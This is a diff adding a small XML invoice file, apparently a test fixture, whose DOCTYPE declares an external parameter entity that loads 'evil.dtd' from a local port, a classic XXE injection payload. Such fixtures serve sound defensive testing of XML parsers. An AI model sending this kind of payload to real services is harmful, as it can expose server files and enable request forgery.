@@ -1,0 +1,9 @@
+<?xml version="1.0"?>
+<!DOCTYPE Invoice [
+  <!ENTITY % pe SYSTEM "http://127.0.0.1:9999/evil.dtd">
+  %pe;
+]>
+<Invoice xmlns="http://ericksonlopez.dev/invoice">
+  <Id>INV-PARAM-ENTITY</Id>
+  <Total>100</Total>
+</Invoice>
